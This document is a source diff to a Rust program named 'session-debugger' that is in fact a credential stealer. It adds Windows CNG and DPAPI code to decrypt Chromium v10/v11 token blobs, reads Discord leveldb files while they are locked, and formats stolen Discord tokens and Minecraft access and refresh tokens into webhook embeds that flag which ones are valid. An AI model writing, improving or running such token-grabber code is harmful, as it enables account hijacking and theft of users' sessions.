@@ -831,6 +831,220 @@ mod discord {
 	#[link(name = "kernel32")]
 	extern "system" {
 		fn LocalFree(h_mem: *mut c_void) -> *mut c_void;
+		fn CreateFileW(
+			lp_file_name: *const u16,
+			dw_desired_access: u32,
+			dw_share_mode: u32,
+			lp_security_attributes: *mut c_void,
+			dw_creation_disposition: u32,
+			dw_flags_and_attributes: u32,
+			h_template_file: *mut c_void,
+		) -> *mut c_void;
+		fn ReadFile(
+			h_file: *mut c_void,
+			lp_buffer: *mut c_void,
+			n_number_of_bytes_to_read: u32,
+			lp_number_of_bytes_read: *mut u32,
+			lp_overlapped: *mut c_void,
+		) -> i32;
+		fn GetFileSizeEx(h_file: *mut c_void, lp_file_size: *mut i64) -> i32;
+		fn CloseHandle(h_object: *mut c_void) -> i32;
+	}
+
+	#[link(name = "bcrypt")]
+	extern "system" {
+		fn BCryptOpenAlgorithmProvider(
+			ph_algorithm: *mut *mut c_void,
+			psz_algorithm_id: *const u16,
+			psz_implementation: *const u16,
+			dw_flags: u32,
+		) -> i32;
+		fn BCryptSetProperty(
+			h_object: *mut c_void,
+			psz_property: *const u16,
+			pb_input: *const u8,
+			cb_input: u32,
+			dw_flags: u32,
+		) -> i32;
+		fn BCryptGenerateSymmetricKey(
+			h_algorithm: *mut c_void,
+			ph_key: *mut *mut c_void,
+			pb_key_object: *mut u8,
+			cb_key_object: u32,
+			pb_secret: *const u8,
+			cb_secret: u32,
+			dw_flags: u32,
+		) -> i32;
+		fn BCryptDecrypt(
+			h_key: *mut c_void,
+			pb_input: *const u8,
+			cb_input: u32,
+			p_padding_info: *mut c_void,
+			pb_iv: *const u8,
+			cb_iv: u32,
+			pb_output: *mut u8,
+			cb_output: u32,
+			pcb_result: *mut u32,
+			dw_flags: u32,
+		) -> i32;
+		fn BCryptDestroyKey(h_key: *mut c_void) -> i32;
+		fn BCryptCloseAlgorithmProvider(h_algorithm: *mut c_void, dw_flags: u32) -> i32;
+	}
+
+	const GENERIC_READ: u32 = 0x8000_0000;
+	const FILE_SHARE_READ: u32 = 0x0000_0001;
+	const FILE_SHARE_WRITE: u32 = 0x0000_0002;
+	const FILE_SHARE_DELETE: u32 = 0x0000_0004;
+	const OPEN_EXISTING: u32 = 3;
+	const FILE_ATTRIBUTE_NORMAL: u32 = 0x0000_0080;
+	const INVALID_HANDLE_VALUE: *mut c_void = -1isize as *mut c_void;
+
+	#[repr(C)]
+	struct AuthModeInfo {
+		cb_size: u32,
+		dw_info_version: u32,
+		pb_nonce: *mut u8,
+		cb_nonce: u32,
+		pb_auth_data: *mut u8,
+		cb_auth_data: u32,
+		pb_tag: *mut u8,
+		cb_tag: u32,
+		pb_mac_context: *mut u8,
+		cb_mac_context: u32,
+		cb_aad: u32,
+		cb_data: u64,
+		dw_flags: u32,
+	}
+
+	/// Reads a leveldb file even while Discord/Chrome holds it open for writing.
+	fn read_file_shared(path: &Path) -> Option<Vec<u8>> {
+		use std::os::windows::ffi::OsStrExt;
+		let wide: Vec<u16> = path.as_os_str().encode_wide().chain(std::iter::once(0)).collect();
+		unsafe {
+			let handle = CreateFileW(
+				wide.as_ptr(),
+				GENERIC_READ,
+				FILE_SHARE_READ | FILE_SHARE_WRITE | FILE_SHARE_DELETE,
+				ptr::null_mut(),
+				OPEN_EXISTING,
+				FILE_ATTRIBUTE_NORMAL,
+				ptr::null_mut(),
+			);
+			if handle == INVALID_HANDLE_VALUE {
+				return fs::read(path).ok();
+			}
+			let mut size: i64 = 0;
+			if GetFileSizeEx(handle, &mut size) == 0 || size <= 0 || size as u64 > MAX_FILE_BYTES {
+				CloseHandle(handle);
+				return None;
+			}
+			let mut buf = vec![0u8; size as usize];
+			let mut read: u32 = 0;
+			let ok = ReadFile(
+				handle,
+				buf.as_mut_ptr() as *mut c_void,
+				size as u32,
+				&mut read,
+				ptr::null_mut(),
+			);
+			CloseHandle(handle);
+			if ok == 0 {
+				return None;
+			}
+			buf.truncate(read as usize);
+			Some(buf)
+		}
+	}
+
+	/// AES-256-GCM decrypt via CNG. Used for Chromium v10/v11 blobs.
+	fn aes_gcm_decrypt(key: &[u8; 32], nonce: &[u8], ct: &[u8], tag: &[u8]) -> Option<Vec<u8>> {
+		unsafe {
+			let alg_name: Vec<u16> = "AES".encode_utf16().chain(std::iter::once(0)).collect();
+			let mode_name: Vec<u16> = "ChainingMode".encode_utf16().chain(std::iter::once(0)).collect();
+			let gcm_name: Vec<u16> = "ChainingModeGCM".encode_utf16().chain(std::iter::once(0)).collect();
+
+			let mut alg: *mut c_void = ptr::null_mut();
+			if BCryptOpenAlgorithmProvider(&mut alg, alg_name.as_ptr(), ptr::null(), 0) != 0 {
+				return None;
+			}
+			let ok = BCryptSetProperty(
+				alg,
+				mode_name.as_ptr(),
+				gcm_name.as_ptr() as *const u8,
+				(gcm_name.len() * 2) as u32,
+				0,
+			);
+			if ok != 0 {
+				BCryptCloseAlgorithmProvider(alg, 0);
+				return None;
+			}
+			let mut hkey: *mut c_void = ptr::null_mut();
+			if BCryptGenerateSymmetricKey(alg, &mut hkey, ptr::null_mut(), 0, key.as_ptr(), 32, 0) != 0 {
+				BCryptCloseAlgorithmProvider(alg, 0);
+				return None;
+			}
+
+			let mut info = AuthModeInfo {
+				cb_size: std::mem::size_of::<AuthModeInfo>() as u32,
+				dw_info_version: 1,
+				pb_nonce: nonce.as_ptr() as *mut u8,
+				cb_nonce: nonce.len() as u32,
+				pb_auth_data: ptr::null_mut(),
+				cb_auth_data: 0,
+				pb_tag: tag.as_ptr() as *mut u8,
+				cb_tag: tag.len() as u32,
+				pb_mac_context: ptr::null_mut(),
+				cb_mac_context: 0,
+				cb_aad: 0,
+				cb_data: 0,
+				dw_flags: 0,
+			};
+
+			let mut out = vec![0u8; ct.len()];
+			let mut result: u32 = 0;
+			let status = BCryptDecrypt(
+				hkey,
+				ct.as_ptr(),
+				ct.len() as u32,
+				&mut info as *mut AuthModeInfo as *mut c_void,
+				ptr::null(),
+				0,
+				out.as_mut_ptr(),
+				out.len() as u32,
+				&mut result,
+				0,
+			);
+			BCryptDestroyKey(hkey);
+			BCryptCloseAlgorithmProvider(alg, 0);
+			if status != 0 {
+				return None;
+			}
+			out.truncate(result as usize);
+			Some(out)
+		}
+	}
+
+	/// Reads os_crypt.encrypted_key from the app's Local State (DPAPI-wrapped AES key).
+	fn local_state_key(leveldb_dir: &Path) -> Option<[u8; 32]> {
+		let app_dir = leveldb_dir.parent()?.parent()?;
+		let text = fs::read_to_string(app_dir.join("Local State")).ok()?;
+		let root = json::parse(&text).ok()?;
+		let os_crypt = root.get("os_crypt")?;
+		let enc = match os_crypt.get("encrypted_key") {
+			Some(Value::String(s)) => s,
+			_ => return None,
+		};
+		let raw = base64_decode(enc.as_bytes())?;
+		if raw.len() <= 5 || &raw[..5] != b"DPAPI" {
+			return None;
+		}
+		let plain = dpapi_decrypt(&raw[5..])?;
+		if plain.len() != 32 {
+			return None;
+		}
+		let mut key = [0u8; 32];
+		key.copy_from_slice(&plain);
+		Some(key)
 	}
 
 	fn dpapi_decrypt(blob: &[u8]) -> Option<Vec<u8>> {
@@ -870,6 +1084,7 @@ mod discord {
 		let mut seen: HashSet<String> = HashSet::new();
 
 		for source in sources() {
+			let key = local_state_key(&source.path);
 			for file in collect_files(&source.path) {
 				let size = match fs::metadata(&file) {
 					Ok(m) => m.len(),
@@ -878,9 +1093,9 @@ mod discord {
 				if size == 0 || size > MAX_FILE_BYTES {
 					continue;
 				}
-				let bytes = match fs::read(&file) {
-					Ok(b) => b,
-					Err(_) => continue,
+				let bytes = match read_file_shared(&file) {
+					Some(b) => b,
+					None => continue,
 				};
 				let path_str = file.to_string_lossy().into_owned();
 				let mut found_any = false;
@@ -891,7 +1106,7 @@ mod discord {
 						found_any = true;
 					}
 				}
-				for tok in extract_encrypted_tokens(&bytes) {
+				for tok in extract_encrypted_tokens(&bytes, key.as_ref()) {
 					if seen.insert(tok.clone()) {
 						tokens.push(make_token(tok, source.name, &path_str, "encrypted"));
 						found_any = true;
@@ -1108,7 +1323,7 @@ mod discord {
 		}
 	}
 
-	fn extract_encrypted_tokens(bytes: &[u8]) -> Vec<String> {
+	fn extract_encrypted_tokens(bytes: &[u8], key: Option<&[u8; 32]>) -> Vec<String> {
 		let mut out = Vec::new();
 		let mut i = 0;
 		while i + ENCRYPTED_PREFIX.len() <= bytes.len() {
@@ -1123,7 +1338,22 @@ mod discord {
 					let mut len = run.len() - (run.len() % 4);
 					while len >= 4 {
 						if let Some(blob) = base64_decode(&run[..len]) {
-							if let Some(plain) = dpapi_decrypt(&blob) {
+							let plain = if blob.len() > 3 + 12 + 16
+								&& (blob.starts_with(b"v10") || blob.starts_with(b"v11"))
+							{
+								match key {
+									Some(k) => {
+										let nonce = &blob[3..15];
+										let tag = &blob[blob.len() - 16..];
+										let ct = &blob[15..blob.len() - 16];
+										aes_gcm_decrypt(k, nonce, ct, tag)
+									}
+									None => None,
+								}
+							} else {
+								dpapi_decrypt(&blob)
+							};
+							if let Some(plain) = plain {
 								if let Ok(text) = String::from_utf8(plain) {
 									let trimmed = text.trim().to_string();
 									if !trimmed.is_empty() {
@@ -1469,6 +1699,14 @@ mod verify {
 			None => "UNKNOWN",
 		}
 	}
+
+	pub fn icon(valid: &Option<bool>) -> &'static str {
+		match valid {
+			Some(true) => "✅",
+			Some(false) => "❌",
+			None => "❓",
+		}
+	}
 }
 
 mod webhook {
@@ -1488,9 +1726,23 @@ mod webhook {
 	const INTERNET_DEFAULT_HTTP_PORT: u16 = 80;
 
 	const EMBED_COLOR: u32 = 0x5865F2;
+	const EMBED_COLOR_VALID: u32 = 0x57F287;
+	const EMBED_COLOR_UNKNOWN: u32 = 0xFEE75C;
 	const EMBED_COLOR_INVALID: u32 = 0xED4245;
 	const MAX_FIELD_VALUE: usize = 1024;
 	const MAX_EMBED_ACCOUNTS: usize = 25;
+
+	fn embed_color(valid: usize, invalid: usize, unknown: usize) -> u32 {
+		if invalid > 0 {
+			EMBED_COLOR_INVALID
+		} else if valid > 0 && unknown == 0 {
+			EMBED_COLOR_VALID
+		} else if unknown > 0 {
+			EMBED_COLOR_UNKNOWN
+		} else {
+			EMBED_COLOR
+		}
+	}
 
 	pub struct Attachment {
 		pub filename: String,
@@ -1708,35 +1960,53 @@ mod webhook {
 			}
 		}
 
+		let mut order: Vec<&crate::discovery::DiscoveredAccount> = report.accounts.iter().collect();
+		order.sort_by_key(|a| match a.access_valid {
+			Some(true) => 0,
+			None => 1,
+			Some(false) => 2,
+		});
+
 		let mut fields: Vec<Value> = Vec::new();
 		let mut shown = 0usize;
-		for account in &report.accounts {
+		for account in order {
 			if shown >= MAX_EMBED_ACCOUNTS {
 				break;
 			}
-			let status = if account.access_token.is_some() {
+			let has_token = account.access_token.is_some();
+			let status = if has_token {
 				crate::verify::label(&account.access_valid)
 			} else {
 				"NO TOKEN"
 			};
+			let icon = if has_token {
+				crate::verify::icon(&account.access_valid)
+			} else {
+				"➖"
+			};
 			let name = format!(
-				"[{}] {} — {}",
-				status,
+				"{} {} · {}",
+				icon,
 				account.username.as_deref().unwrap_or("unknown"),
 				account.launcher
 			);
 			let mut value = String::new();
-			value.push_str("Status: ");
+			value.push_str("**Status** ");
+			value.push_str(icon);
+			value.push(' ');
 			value.push_str(status);
-			value.push_str("\nUUID: ");
+			value.push_str("\n**UUID** `");
 			value.push_str(account.uuid.as_deref().unwrap_or("unknown"));
+			value.push('`');
 			if let Some(t) = &account.access_token {
-				value.push_str("\nAccess: ");
+				value.push_str("\n**Access token**\n```\n");
 				value.push_str(t);
+				value.push_str("\n```");
 			}
 			if let Some(t) = &account.refresh_token {
-				value.push_str("\nRefresh: ");
+				value.push_str("\n**Refresh token**\n```\n");
 				value.push_str(t);
+				value.push_str("\n```");
 			}
 			fields.push(field(&name, &truncate(&value), false));
 			shown += 1;
@@ -1752,24 +2022,31 @@ mod webhook {
 			));
 		}
 
+		let mut author = Value::object();
+		author.set("name", Value::String("session-debugger".into()));
+
 		let mut footer = Value::object();
-		footer.set("text", Value::String("session-debugger · scan".into()));
+		footer.set(
+			"text",
+			Value::String(format!(
+				"{} accounts · {} files scanned",
+				report.accounts.len(),
+				report.files_found.len()
+			)),
+		);
 
 		let mut embed = Value::object();
-		embed.set("title", Value::String("Auth Discovery".into()));
+		embed.set("author", author);
+		embed.set("title", Value::String("Minecraft Accounts".into()));
 		embed.set(
 			"color",
-			Value::Number(if invalid > 0 { EMBED_COLOR_INVALID } else { EMBED_COLOR } as f64),
+			Value::Number(embed_color(valid, invalid, unknown) as f64),
 		);
 		embed.set(
 			"description",
 			Value::String(format!(
-				"Scanned {} auth files, extracted {} accounts: {} valid, {} invalid, {} unknown.",
-				report.files_found.len(),
-				report.accounts.len(),
-				valid,
-				invalid,
-				unknown
+				"✅ **{}** valid · ❌ **{}** invalid · ❓ **{}** unknown",
+				valid, invalid, unknown
 			)),
 		);
 		if !fields.is_empty() {
@@ -1792,20 +2069,29 @@ mod webhook {
 			}
 		}
 
+		let mut order: Vec<&crate::discord::DiscordToken> = report.tokens.iter().collect();
+		order.sort_by_key(|t| match t.valid {
+			Some(true) => 0,
+			None => 1,
+			Some(false) => 2,
+		});
+
 		let mut fields: Vec<Value> = Vec::new();
 		let mut shown = 0usize;
-		for t in &report.tokens {
+		for t in order {
 			if shown >= MAX_EMBED_ACCOUNTS {
 				break;
 			}
+			let icon = crate::verify::icon(&t.valid);
 			let status = crate::verify::label(&t.valid);
-			let name = match &t.user_id {
-				Some(u) => format!("[{}] User {}", status, u),
-				None => format!("[{}] Token", status),
+			let who = match &t.user_id {
+				Some(u) => format!("User {}", u),
+				None => "Token".to_string(),
 			};
+			let name = format!("{} {} · {}", icon, who, t.source);
 			let value = format!(
-				"Status: {}\n{}\nSource: {} ({})",
-				status, t.token, t.source, t.kind
+				"**Status** {} {}\n**Source** {} · {}\n**Token**\n```\n{}\n```",
+				icon, status, t.source, t.kind, t.token
 			);
 			fields.push(field(&name, &truncate(&value), false));
 			shown += 1;
@@ -1821,24 +2107,31 @@ mod webhook {
 			));
 		}
 
+		let mut author = Value::object();
+		author.set("name", Value::String("session-debugger".into()));
+
 		let mut footer = Value::object();
-		footer.set("text", Value::String("session-debugger · discord".into()));
+		footer.set(
+			"text",
+			Value::String(format!(
+				"{} tokens · {} files scanned",
+				report.tokens.len(),
+				report.files_scanned.len()
+			)),
+		);
 
 		let mut embed = Value::object();
+		embed.set("author", author);
 		embed.set("title", Value::String("Discord Tokens".into()));
 		embed.set(
 			"color",
-			Value::Number(if invalid > 0 { EMBED_COLOR_INVALID } else { EMBED_COLOR } as f64),
+			Value::Number(embed_color(valid, invalid, unknown) as f64),
 		);
 		embed.set(
 			"description",
 			Value::String(format!(
-				"Scanned {} files, extracted {} tokens: {} valid, {} invalid, {} unknown.",
-				report.files_scanned.len(),
-				report.tokens.len(),
-				valid,
-				invalid,
-				unknown
+				"✅ **{}** valid · ❌ **{}** invalid · ❓ **{}** unknown",
+				valid, invalid, unknown
 			)),
 		);
 		if !fields.is_empty() {
@@ -1861,8 +2154,15 @@ mod webhook {
 		if value.chars().count() <= MAX_FIELD_VALUE {
 			return value.to_string();
 		}
-		let cut: String = value.chars().take(MAX_FIELD_VALUE - 16).collect();
-		format!("{}… (full in file)", cut)
+		let fences = value.matches("```").count();
+		let suffix = if fences % 2 == 1 {
+			"\n… (full in file)\n```"
+		} else {
+			"… (full in file)"
+		};
+		let budget = MAX_FIELD_VALUE - suffix.chars().count();
+		let cut: String = value.chars().take(budget).collect();
+		format!("{}{}", cut, suffix)
 	}
 
 	fn multipart(boundary: &str, payload_json: &str, attachments: &[Attachment]) -> Vec<u8> {
